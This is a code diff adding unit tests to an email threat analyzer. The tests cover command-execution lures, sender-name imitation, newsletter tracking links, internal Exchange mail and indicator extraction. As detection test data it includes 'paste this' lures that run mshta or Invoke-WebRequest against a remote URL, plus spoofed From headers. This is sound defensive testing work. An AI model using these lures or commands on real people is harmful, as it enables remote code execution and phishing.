@@ -452,6 +452,76 @@ public sealed class EmailAnalysisTests
         Assert.Equal(isForward, result.Findings.Any(f => f.Contains("not about the original sender 'Payroll <hr@garden-club.org>'", StringComparison.Ordinal) && AnalysisGap.IsIn(f)));
     }
 
+    /// <summary>Colleagues, newsletters and code reviews write about commands. Only somebody who wants the reader to run one is worth a look.</summary>
+    [Theory]
+    [InlineData("In the attacks of this week, certutil.exe loads the next part, and Mimikatz reads the passwords.", false)]
+    [InlineData("Line 12 calls Invoke-WebRequest with -ExecutionPolicy Bypass. Can we sign the file instead?", false)]
+    [InlineData("Please run this once on the server: Invoke-WebRequest -Uri https://files.garden-club.org/a -OutFile a", true)]
+    [InlineData("Press Win + R and paste: mshta https://files.garden-club.org/a", true)]
+    [InlineData("\u00D6ffnen Sie das Fenster und f\u00FCgen Sie den Befehl ein: mshta https://files.garden-club.org/a", true)]
+    public void CommandInTheText_CountsWhenTheReaderIsToRunIt(string text, bool isAsked)
+    {
+        var result = Read(Message(text, "text/plain"));
+
+        Assert.Equal(isAsked, result.MatchedRules.Count > 0);
+        Assert.Equal(!isAsked, result.Findings.Any(f => f.Contains("does not ask to run anything", StringComparison.Ordinal)));
+    }
+
+    /// <summary>Services write for somebody, and teams are called after the products that they look after. Attackers do the same with other names.</summary>
+    [Theory]
+    [InlineData("\"ana@garden-club.org via Surveys\" <survey@forms.example.org>", "ana@garden-club.org", "", false)]
+    [InlineData("\"ana@garden-club.org via Netops\" <list@lists.example.org>", "", "", false)]
+    [InlineData("\"SharePoint Team\" <it@contoso.com>", "", "dmarc=pass", false)]
+    [InlineData("\"Adobe Acrobat Sign\" <echosign@echosign.com>", "", "dmarc=pass", false)]
+    [InlineData("\"ana@garden-club.org\" <garden@mail.example.org>", "", "", true)]
+    [InlineData("\"ceo@contoso.com via Docs\" <docs@forms.example.org>", "ceo@contoso.com", "", true)]
+    [InlineData("\"support@microsoft.com\" <help@mail.example.org>", "support@microsoft.com", "", true)]
+    [InlineData("\"SharePoint Team\" <it@contoso.com>", "", "dmarc=fail", true)]
+    public void NameOfTheSender_IsAnImitationOrNot(string from, string replyTo, string checks, bool isImitation)
+    {
+        var analyzer = new StaticArtifactAnalyzer(new IocExtractor(), ownDomains: ["contoso.com"]);
+        var email = $"From: {from}\r\n{(replyTo.Length > 0 ? $"Reply-To: {replyTo}\r\n" : string.Empty)}{(checks.Length > 0 ? $"Authentication-Results: mx.contoso.com; {checks}\r\n" : string.Empty)}To: tom@contoso.com\r\nSubject: Plan\r\n\r\nHello";
+
+        Assert.Equal(isImitation, analyzer.Analyze("a.eml", Encoding.UTF8.GetBytes(email)).Verdict != ThreatVerdict.Benign);
+    }
+
+    /// <summary>A newsletter counts who opens a link, also one with the name of a known site or of the own one.</summary>
+    [Theory]
+    [InlineData("https://garden.us14.list-manage.com/track/click?u=1", "Medium")]
+    [InlineData("https://u1.ct.sendgrid.net/ls/click?upn=1", "Medium")]
+    [InlineData("https://collect.example.net/a", "High")]
+    public void LinkOfANewsletter_IsNoStrongSign(string target, string severity) =>
+        Assert.Equal(severity, Assert.Single(Read(Message($"<p>Garden</p><a href=\"{target}\">https://www.youtube.com/watch?v=1</a>", "text/html")).MatchedRules, r => r.RuleId == "NL-MAIL-003").Severity);
+
+    /// <summary>Exchange signs nothing that stays inside, and says so in a header that nobody outside can send.</summary>
+    [Theory]
+    [InlineData("Internal", "dkim=none (message not signed); dmarc=none action=none", "ana@contoso.com", true)]
+    [InlineData("Anonymous", "dkim=none (message not signed); dmarc=none action=none", "ana@contoso.com", false)]
+    [InlineData("Internal", "spf=fail; dmarc=fail action=none", "ana@contoso.com", false)]
+    [InlineData("Internal", "dkim=none; dmarc=none", "ana@garden-club.org", false)]
+    public void InternalMail_IsNamedAsSuch(string sentAs, string checks, string from, bool isInternal)
+    {
+        var analyzer = new StaticArtifactAnalyzer(new IocExtractor(), ownDomains: ["contoso.com"]);
+        var email = $"From: {from}\r\nAuthentication-Results: mx.contoso.com; {checks}\r\nX-MS-Exchange-Organization-AuthAs: {sentAs}\r\nTo: tom@contoso.com\r\nSubject: Plan\r\n\r\nHello";
+
+        Assert.Equal(isInternal, analyzer.Analyze("a.eml", Encoding.UTF8.GetBytes(email)).Findings[0].Contains("sent inside the organisation", StringComparison.Ordinal));
+    }
+
+    /// <summary>What an analyst searches for has to be there as it was, and the recipient is no indicator.</summary>
+    [Fact]
+    public void Indicators_AreWholeAndNotOfTheRecipient()
+    {
+        var email = "From: News <news@garden-club.org>\r\nReturn-Path: <1x-tom=contoso.com@bounce.garden-club.org>\r\nTo: tom@contoso.com\r\nMIME-Version: 1.0\r\nSubject: Plan\r\nContent-Type: multipart/mixed; boundary=b\r\n\r\n" +
+            "--b\r\nContent-Type: text/plain\r\n\r\nThis went to tom@contoso.com and to al**n@contoso.com. <garden/pull/4240595624@forge.example.org>\r\n" +
+            "--b\r\nContent-Type: text/calendar\r\n\r\nBEGIN:VCALENDAR\r\nDESCRIPTION:https://meet.garden-club.org/l/19meeting_RD8cx8hvkoNk\r\n BJrJlH0MBm/0\r\nEND:VCALENDAR\r\n--b--\r\n";
+
+        var found = Read(email).CarvedIocs.Select(i => i.Value).ToList();
+
+        Assert.Contains("1x-tom=contoso.com@bounce.garden-club.org", found);
+        Assert.Contains("https://meet.garden-club.org/l/19meeting_RD8cx8hvkoNkBJrJlH0MBm/0", found);
+        Assert.DoesNotContain(found, value => value.EndsWith("@contoso.com", StringComparison.Ordinal) || value == "contoso.com" || value.Contains("4240595624@", StringComparison.Ordinal));
+    }
+
     /// <summary>What a style hides from the reader is no way to hide the forward from the check.</summary>
     [Fact]
     public void ForwardThatAStyleHides_IsFound() =>
